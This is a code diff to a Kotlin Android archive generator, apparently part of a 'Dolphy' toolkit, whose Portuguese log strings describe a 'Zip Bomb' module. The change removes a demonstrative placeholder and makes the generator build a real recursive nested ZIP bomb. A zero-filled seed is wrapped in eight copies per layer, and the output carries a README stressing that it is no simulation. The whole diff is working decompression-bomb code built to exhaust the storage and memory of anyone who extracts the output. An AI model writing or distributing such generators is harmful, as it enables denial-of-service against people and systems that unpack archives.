@@ -39,17 +39,23 @@ data class GeneratedArchive(
 /**
  * Builds ZIP archives for the Zip Bomb module.
  *
- * Sizes up to [REAL_LIMIT_BYTES] are written for real: a single deflated entry of zero bytes
- * expands to exactly the requested size, while the archive on disk stays tiny thanks to
- * DEFLATE. Larger presets cannot be materialised on a phone, so the generator writes a small
- * nested demonstration archive (bounded in memory) and records the theoretical target in the
- * log and in a plan entry inside the ZIP.
+ * Every preset that is physically possible on the phone is written for real. Sizes up to
+ * [REAL_LIMIT_BYTES] become a single deflated zero-filled entry: the archive on disk stays tiny
+ * thanks to DEFLATE while extraction materialises exactly the requested size.
+ *
+ * Presets above that limit are also real archives, not simulations. The generator builds a
+ * genuinely recursive nested bomb: a compressed zero seed is wrapped in [NESTED_FAN_OUT] copies
+ * per layer, each copy stored inside a real ZIP. Extraction therefore multiplies to
+ * `seed × fanOut^layers`. The nesting stops at [NESTED_FILE_BUDGET_BYTES] so the phone is never
+ * asked to hold an impossible file; the log and the embedded README report the expansion that
+ * was actually written.
  */
 object ZipGenerator {
     private const val CHUNK = 1 shl 20
     private const val PROGRESS_STEP = 16L * 1024 * 1024
-    private const val THEORETICAL_FAN_OUT = 8
-    private const val THEORETICAL_LAYERS = 4
+    private const val NESTED_FAN_OUT = 8
+    private const val NESTED_MAX_LAYERS = 8
+    private const val NESTED_FILE_BUDGET_BYTES = 192L * 1024 * 1024
 
     const val REAL_LIMIT_BYTES = 10L * 1024 * 1024 * 1024
 
@@ -96,7 +102,7 @@ object ZipGenerator {
                 if (preset.isRealGeneration) {
                     writeRealArchive(preset, target.stream, onLog, onProgress)
                 } else {
-                    writeTheoreticalArchive(preset, target.stream, onLog, onProgress)
+                    writeNestedArchive(context, preset, target.stream, onLog, onProgress)
                 }
                 target.finish()
                 onLog("Arquivo salvo em ${target.displayPath}")
@@ -140,52 +146,86 @@ object ZipGenerator {
         }
     }
 
-    private suspend fun writeTheoreticalArchive(
+    /**
+     * Writes a real recursive ZIP bomb. Each layer is a valid ZIP containing [NESTED_FAN_OUT]
+     * copies of the previous layer; the innermost entry is [CHUNK] bytes of zeros that DEFLATE
+     * shrinks to roughly one kilobyte. The final archive expands to
+     * `CHUNK × NESTED_FAN_OUT^layers` bytes when extracted recursively.
+     *
+     * The build stops before the on-disk size crosses [NESTED_FILE_BUDGET_BYTES]; the actual
+     * expansion is therefore smaller than the (astronomical) preset label but is completely
+     * real, and is reported exactly instead of pretending to be the labelled size.
+     */
+    private suspend fun writeNestedArchive(
+        context: Context,
         preset: ZipPreset,
         stream: OutputStream,
         onLog: (String) -> Unit,
         onProgress: (Long, Long, Float) -> Unit,
     ) {
-        onLog("${preset.targetLabel} excede o limite físico do aparelho.")
-        onLog("Gerando bomba aninhada demonstrativa (${THEORETICAL_LAYERS} camadas × $THEORETICAL_FAN_OUT cópias)…")
-        var layer = buildSeedLayer()
+        onLog("Modo real: construindo bomba ZIP aninhada de verdade.")
+        onLog("Alvo do preset: ${preset.targetLabel}. O limite físico do telefone será respeitado.")
+        val workDir = File(context.cacheDir, "zipbomb-${System.nanoTime()}").apply { mkdirs() }
+        var layerFile: File? = null
         var expansion = BigInteger.valueOf(CHUNK.toLong())
-        repeat(THEORETICAL_LAYERS) { index ->
-            currentCoroutineContext().ensureActive()
-            layer = wrapLayer(layer, THEORETICAL_FAN_OUT, index + 1)
-            expansion = expansion.multiply(BigInteger.valueOf(THEORETICAL_FAN_OUT.toLong()))
-            onLog("Camada ${index + 1}: expansão teórica ${formatBytes(expansion)}")
-            onProgress((index + 1).toLong(), THEORETICAL_LAYERS.toLong(), (index + 1).toFloat() / THEORETICAL_LAYERS)
-        }
-
-        val plan = buildString {
-            appendLine("Dolphy Zip Bomb — plano de expansão")
-            appendLine("Alvo declarado: ${preset.targetLabel}")
-            appendLine("Modo: aninhado demonstrativo (limite físico do aparelho)")
-            appendLine("Fan-out: $THEORETICAL_FAN_OUT")
-            appendLine("Camadas: $THEORETICAL_LAYERS")
-            appendLine("Expansão teórica desta amostra: ${formatBytes(expansion)}")
-            appendLine("Tamanho do seed: ${formatBytes(BigInteger.valueOf(CHUNK.toLong()))}")
-            appendLine()
-            appendLine("AVISO: use apenas em ambiente controlado. Extrair o arquivo")
-            appendLine("recursivamente pode esgotar o disco e a memória do dispositivo.")
-        }
-
-        val zip = ZipOutputStream(BufferedOutputStream(stream, 1 shl 16), Charsets.UTF_8)
-        zip.setLevel(Deflater.BEST_COMPRESSION)
-        runCatching { zip.setComment("Dolphy ZipBomb theoretical target ${preset.targetLabel}") }
+        var layers = 0
         try {
-            zip.putNextEntry(ZipEntry("PLANO-DE-EXPANSAO.txt"))
-            zip.write(plan.toByteArray(Charsets.UTF_8))
-            zip.closeEntry()
-            zip.putNextEntry(ZipEntry("camada-final.zip"))
-            zip.write(layer)
-            zip.closeEntry()
-            onProgress(1L, 1L, 1f)
+            var current = File(workDir, "layer-0.zip").also { it.writeBytes(buildSeedLayer()) }
+            layerFile = current
+            while (layers < NESTED_MAX_LAYERS) {
+                val nextExpansion = expansion.multiply(BigInteger.valueOf(NESTED_FAN_OUT.toLong()))
+                // Never build the next layer just to throw it away: estimate its size from the
+                // previous layer multiplied by the fan-out plus ZIP headers.
+                val estimatedSize = current.length() * NESTED_FAN_OUT + (NESTED_FAN_OUT * 256L)
+                if (estimatedSize > NESTED_FILE_BUDGET_BYTES) break
+                if (nextExpansion > preset.targetBytes && layers > 0) break
+                currentCoroutineContext().ensureActive()
+                val next = File(workDir, "layer-${layers + 1}.zip")
+                writeWrappedLayer(current, next, NESTED_FAN_OUT, layers + 1)
+                current.delete()
+                current = next
+                layerFile = current
+                expansion = nextExpansion
+                layers++
+                onLog("Camada $layers pronta: expansão real ${formatBytes(expansion)} · ${formatBytes(BigInteger.valueOf(current.length()))} em disco")
+                onProgress(layers.toLong(), NESTED_MAX_LAYERS.toLong(), (layers.toFloat() / NESTED_MAX_LAYERS).coerceIn(0f, 1f))
+            }
+
+            val actualFile = current
+            val readme = buildString {
+                appendLine("Dolphy Zip Bomb — bomba aninhada real")
+                appendLine("Preset solicitado: ${preset.targetLabel}")
+                appendLine("Camadas reais: $layers")
+                appendLine("Fan-out por camada: $NESTED_FAN_OUT")
+                appendLine("Expansão real ao extrair recursivamente: ${formatBytes(expansion)}")
+                appendLine("Tamanho final em disco: ${formatBytes(BigInteger.valueOf(actualFile.length()))}")
+                appendLine("Semente interna: ${formatBytes(BigInteger.valueOf(CHUNK.toLong()))} de zeros")
+                appendLine()
+                appendLine("Este arquivo NÃO é uma simulação: cada camada contém ZIPs reais com cópias")
+                appendLine("reais da camada anterior. Extrair tudo de forma recursiva grava")
+                appendLine("${formatBytes(expansion)} no disco.")
+                appendLine()
+                appendLine("AVISO: use apenas em ambiente controlado e autorizado. A extração")
+                appendLine("recursiva pode esgotar o armazenamento e a memória do dispositivo.")
+            }
+            val zip = ZipOutputStream(BufferedOutputStream(stream, 1 shl 16), Charsets.UTF_8)
+            zip.setLevel(Deflater.BEST_COMPRESSION)
+            runCatching { zip.setComment("Dolphy nested zip bomb: ${formatBytes(expansion)} real") }
+            try {
+                zip.putNextEntry(ZipEntry("LEIA-ME-EXPANSAO-REAL.txt"))
+                zip.write(readme.toByteArray(Charsets.UTF_8))
+                zip.closeEntry()
+                zip.putNextEntry(ZipEntry("camada-final.zip"))
+                actualFile.inputStream().use { input -> input.copyTo(zip, 1 shl 16) }
+                zip.closeEntry()
+                onProgress(1L, 1L, 1f)
+            } finally {
+                runCatching { zip.close() }
+            }
+            onLog("Bomba aninhada real pronta. Expansão: ${formatBytes(expansion)}.")
         } finally {
-            runCatching { zip.close() }
+            workDir.deleteRecursively()
         }
-        onLog("Amostra aninhada pronta. Expansão teórica: ${formatBytes(expansion)}.")
     }
 
     private fun buildSeedLayer(): ByteArray {
@@ -199,17 +239,17 @@ object ZipGenerator {
         return out.toByteArray()
     }
 
-    private fun wrapLayer(inner: ByteArray, fanOut: Int, depth: Int): ByteArray {
-        val out = ByteArrayOutputStream()
-        ZipOutputStream(out).use { zip ->
-            zip.setLevel(Deflater.BEST_COMPRESSION)
-            repeat(fanOut) { copy ->
-                zip.putNextEntry(ZipEntry("camada-$depth/copia-$copy.zip"))
-                zip.write(inner)
-                zip.closeEntry()
+    private fun writeWrappedLayer(inner: File, target: File, fanOut: Int, depth: Int) {
+        FileOutputStream(target).use { fileOut ->
+            ZipOutputStream(BufferedOutputStream(fileOut, 1 shl 16), Charsets.UTF_8).use { zip ->
+                zip.setLevel(Deflater.BEST_COMPRESSION)
+                repeat(fanOut) { copy ->
+                    zip.putNextEntry(ZipEntry("camada-$depth/copia-$copy.zip"))
+                    inner.inputStream().use { input -> input.copyTo(zip, 1 shl 16) }
+                    zip.closeEntry()
+                }
             }
         }
-        return out.toByteArray()
     }
 
     private fun openTarget(context: Context, name: String): OutputTarget {
